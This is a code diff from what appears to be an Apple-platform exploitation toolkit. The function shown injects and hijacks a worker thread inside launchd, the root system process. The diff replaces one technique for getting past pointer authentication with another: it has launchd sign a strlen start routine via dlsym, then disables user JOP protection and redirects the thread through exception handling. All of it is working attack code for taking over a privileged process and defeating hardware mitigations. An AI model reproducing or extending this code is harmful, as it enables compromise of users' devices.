@@ -1461,14 +1461,12 @@ BOOL KPRLaunchdWorkerSessionStart(KPRSession *ws, uint64_t launchdTask,
     uint64_t ptMachThrFn = KPRTargetFn(KPRFnAddr("pthread_mach_thread_np"), fnAdjust);
     uint64_t thrResumeFn = KPRTargetFn(KPRFnAddr("thread_resume"), fnAdjust);
     uint64_t thrTermFn = KPRTargetFn(KPRFnAddr("thread_terminate"), fnAdjust);
-    uint64_t thrGetStateFn = KPRTargetFn(KPRFnAddr("thread_get_state"), fnAdjust);
-    uint64_t thrSetStateFn = KPRTargetFn(KPRFnAddr("thread_set_state"), fnAdjust);
-    uint64_t pauseFn = KPRTargetFn(KPRFnAddr("pause"), fnAdjust);
-    if (!pauseFn) pauseFn = KPRTargetFn(KPRFnAddr("getpid"), fnAdjust);
+    uint64_t dlsymFn = KPRTargetFn(KPRFnAddr("dlsym"), fnAdjust);
+    uint64_t strlenFn = KPRTargetFn(KPRFnAddr("strlen"), fnAdjust);
     uint64_t exitFn = KPRTargetFn(KPRFnAddr("pthread_exit"), fnAdjust);
     if (!mallocFn || !freeFn || !setjmpFn || !openFn || !writeFn || !closeFn ||
         !ptCreateSuspFn || !ptMachThrFn || !thrResumeFn ||
-        !thrGetStateFn || !thrSetStateFn || !pauseFn || !exitFn) {
+        !dlsymFn || !strlenFn || !exitFn) {
         if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_SYM_FAIL";
         if (outSummary) *outSummary = @"worker symbol resolution failed";
         return NO;
@@ -1501,18 +1499,31 @@ BOOL KPRLaunchdWorkerSessionStart(KPRSession *ws, uint64_t launchdTask,
         tmpBuf = mr;
 
         uint64_t ptSlot = tmpBuf;
-        uint64_t cntAddr = tmpBuf + 0x100;
-        uint64_t stateBuf = tmpBuf + 0x200;
+        uint64_t strNameAddr = tmpBuf + 0x200;
         uint64_t pathAddr = tmpBuf + 0x500;
         uint64_t zero = 0;
         if (!KPRPlantBytes(&boot, setjmpFn, ptSlot, &zero, sizeof(zero), report, "wrk.zpt") ||
+            !KPRPlantString(&boot, setjmpFn, strNameAddr, "strlen", report, "wrk.symname") ||
             !KPRPlantString(&boot, setjmpFn, pathAddr, ptLocal.UTF8String, report, "wrk.ptpath")) {
             return NO;
         }
 
-        // Never pass 0x1 to pthread_create_suspended_np: bsdthread_create PAC-signs start_routine
-        // before TH_DISABLE_USER_JOP is set, which causes fatal PAC exception (ns 28) on launchd.
-        uint64_t ca[4] = { ptSlot, 0, pauseFn, 0 };
+        // Resolve strlen inside launchd via dlsym so launchd signs start_routine with its own IA key.
+        uint64_t dlArgs[2] = { (uint64_t)(intptr_t)RTLD_DEFAULT, strNameAddr };
+        uint64_t signedStrlen = 0;
+        if (!KPRSessionCall(&boot, dlsymFn, dlArgs, 2, NULL, 0, 6000, &signedStrlen, report, "wrk.dlsym_strlen") ||
+            (signedStrlen & 0x7fffffffffULL) != strlenFn || !KPRIsFnVA(signedStrlen & 0x7fffffffffULL)) {
+            if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_DLSYM_FAIL";
+            if (outSummary) *outSummary = @"worker dlsym(strlen) failed";
+            return NO;
+        }
+        BOOL hasPAC = ((signedStrlen >> 39) != 0);
+        [report appendFormat:@"  [%s] dlsym(strlen)=0x%llx bare=0x%llx hasPAC=%d\n",
+         tag ? tag : "wrk", (unsigned long long)signedStrlen, (unsigned long long)strlenFn, hasPAC];
+
+        // Start suspended at genuine signed strlen(0x1000) so _pthread_start runs cleanly and
+        // strlen faults synchronously in __PAGEZERO without calling thread_set_state from launchd.
+        uint64_t ca[4] = { ptSlot, 0, signedStrlen, 0x1000 };
         uint64_t cr = 0;
         if (!KPRSessionCall(&boot, ptCreateSuspFn, ca, 4, NULL, 0, 6000, &cr, report, "wrk.pt_create_susp") ||
             KPRRetInt32(cr) != 0) {
@@ -1561,7 +1572,7 @@ BOOL KPRLaunchdWorkerSessionStart(KPRSession *ws, uint64_t launchdTask,
             return NO;
         }
 
-        if (!KPRDisableUserJOP(workerThr, report)) {
+        if (!hasPAC && !KPRDisableUserJOP(workerThr, report)) {
             if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_JOP_FAIL";
             if (outSummary) *outSummary = @"worker jop-disable failed";
             return NO;
@@ -1596,80 +1607,6 @@ BOOL KPRLaunchdWorkerSessionStart(KPRSession *ws, uint64_t launchdTask,
             pthread_mutex_unlock(&slot->lock);
         }
 
-        // Now that TH_DISABLE_USER_JOP=1 is set on the suspended worker, rewrite its PC/LR
-        // to canonical bare kKPRFakeLR (0x401) with NO_PTRAUTH=1 so handle_pc_align never sets
-        // the 0x200 PAC-fail bit (which is fatal in launchd) and verifies clean before resume.
-        uint64_t stateCntVal = (uint64_t)ARM_THREAD_STATE64_COUNT;
-        if (!KPRPlantBytes(&boot, setjmpFn, cntAddr, &stateCntVal, sizeof(stateCntVal), report, "wrk.gs_cnt")) {
-            return NO;
-        }
-        uint64_t gsArgs[4] = { (uint64_t)workerPort, ARM_THREAD_STATE64, stateBuf, cntAddr };
-        uint64_t gsRet = 0;
-        if (!KPRSessionCall(&boot, thrGetStateFn, gsArgs, 4, NULL, 0, 6000, &gsRet, report, "wrk.get_state") ||
-            KPRRetInt32(gsRet) != 0) {
-            if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_GETSTATE_FAIL";
-            if (outSummary) *outSummary = @"worker thread_get_state failed";
-            return NO;
-        }
-
-        uint32_t spLo = 0, spHi = 0, origCpsr = 0;
-        if (!KPRReadRemoteU32ViaFile(&boot, openFn, writeFn, closeFn, stateBuf + 0xf8, pathAddr, ptLocal, &spLo, report, "wrk.sp_lo") ||
-            !KPRReadRemoteU32ViaFile(&boot, openFn, writeFn, closeFn, stateBuf + 0xfc, pathAddr, ptLocal, &spHi, report, "wrk.sp_hi") ||
-            !KPRReadRemoteU32ViaFile(&boot, openFn, writeFn, closeFn, stateBuf + 0x108, pathAddr, ptLocal, &origCpsr, report, "wrk.cpsr")) {
-            if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_STATE_READ_FAIL";
-            if (outSummary) *outSummary = @"worker state readback failed";
-            return NO;
-        }
-        uint64_t origSp = ((uint64_t)spHi << 32) | (uint64_t)spLo;
-        if (!KPRIsPlausibleUserPtr(origSp)) {
-            if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_SP_INVALID";
-            if (outSummary) *outSummary = @"worker sp invalid";
-            return NO;
-        }
-
-        uint64_t tailPatch[4] = {
-            kKPRFakeLR,
-            origSp,
-            kKPRFakeLR,
-            (UINT64_C(1) << 32) | (uint64_t)origCpsr,
-        };
-        if (!KPRPlantBytes(&boot, setjmpFn, stateBuf + 0xf0, tailPatch, sizeof(tailPatch), report, "wrk.patch_state")) {
-            return NO;
-        }
-
-        uint64_t ssArgs[4] = { (uint64_t)workerPort, ARM_THREAD_STATE64, stateBuf, ARM_THREAD_STATE64_COUNT };
-        uint64_t ssRet = 0;
-        if (!KPRSessionCall(&boot, thrSetStateFn, ssArgs, 4, NULL, 0, 6000, &ssRet, report, "wrk.set_state") ||
-            KPRRetInt32(ssRet) != 0) {
-            if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_SETSTATE_FAIL";
-            if (outSummary) *outSummary = @"worker thread_set_state failed";
-            return NO;
-        }
-
-        // Re-read kernel state before thread_resume to guarantee zero PAC bits on PC.
-        if (!KPRPlantBytes(&boot, setjmpFn, cntAddr, &stateCntVal, sizeof(stateCntVal), report, "wrk.gs2_cnt")) {
-            return NO;
-        }
-        uint64_t gs2Ret = 0;
-        uint32_t pcLo = 0, pcHi = 0, flOut = 0;
-        if (!KPRSessionCall(&boot, thrGetStateFn, gsArgs, 4, NULL, 0, 6000, &gs2Ret, report, "wrk.verify_state") ||
-            KPRRetInt32(gs2Ret) != 0 ||
-            !KPRReadRemoteU32ViaFile(&boot, openFn, writeFn, closeFn, stateBuf + 0x100, pathAddr, ptLocal, &pcLo, report, "wrk.pc_lo") ||
-            !KPRReadRemoteU32ViaFile(&boot, openFn, writeFn, closeFn, stateBuf + 0x104, pathAddr, ptLocal, &pcHi, report, "wrk.pc_hi") ||
-            !KPRReadRemoteU32ViaFile(&boot, openFn, writeFn, closeFn, stateBuf + 0x10c, pathAddr, ptLocal, &flOut, report, "wrk.flags")) {
-            if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_PC_VERIFY_READ_FAIL";
-            if (outSummary) *outSummary = @"worker verified state readback failed";
-            return NO;
-        }
-        uint64_t verifiedPC = ((uint64_t)pcHi << 32) | (uint64_t)pcLo;
-        [report appendFormat:@"  [%s] verified suspended state: pc=0x%llx sp=0x%llx flags=0x%x\n",
-         tag ? tag : "wrk", (unsigned long long)verifiedPC, (unsigned long long)origSp, flOut];
-        if (verifiedPC != kKPRFakeLR) {
-            if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_PC_PAC_ABORT";
-            if (outSummary) *outSummary = @"worker PC not canonical bare kKPRFakeLR; refusing resume";
-            return NO;
-        }
-
         uint64_t ra[1] = { (uint64_t)workerPort };
         uint64_t rr = 0;
         if (!KPRSessionCall(&boot, thrResumeFn, ra, 1, NULL, 0, 6000, &rr, report, "wrk.resume") ||
@@ -1698,7 +1635,7 @@ BOOL KPRLaunchdWorkerSessionStart(KPRSession *ws, uint64_t launchdTask,
         if (bootExc.exception != EXC_BAD_ACCESS) {
             [report appendFormat:@"  [%s] unexpected worker bootExc=%u pc=0x%llx; exiting worker\n",
              tag ? tag : "wrk", bootExc.exception, (unsigned long long)bootExc.threadState.__pc];
-            if (KPRClearInMachException(workerThr, 3)) {
+            if (KPRDisableUserJOP(workerThr, report) && KPRClearInMachException(workerThr, 3)) {
                 KPRThreadState64 est = bootExc.threadState;
                 est.__x[0] = 0;
                 est.__pc = exitFn;
@@ -1710,6 +1647,23 @@ BOOL KPRLaunchdWorkerSessionStart(KPRSession *ws, uint64_t launchdTask,
             }
             if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_BOOTEXC_UNEXPECTED";
             if (outSummary) *outSummary = @"unexpected worker boot exception";
+            return NO;
+        }
+
+        if (hasPAC && !KPRDisableUserJOP(workerThr, report)) {
+            [report appendFormat:@"  [%s] post-boot jop-disable failed; exiting worker\n", tag ? tag : "wrk"];
+            if (KPRClearInMachException(workerThr, 3)) {
+                KPRThreadState64 est = bootExc.threadState;
+                est.__x[0] = 0;
+                est.__pc = exitFn;
+                est.__lr = kKPRFakeLR;
+                est.__flags = 0x1;
+                KPRSendReply(&bootExc, &est, 0);
+            } else {
+                KPRDeallocPort(bootExc.Head.msgh_remote_port);
+            }
+            if (outVerdict) *outVerdict = @"LAUNCHD_WORKER_JOP_FAIL";
+            if (outSummary) *outSummary = @"worker post-boot jop-disable failed";
             return NO;
         }
 
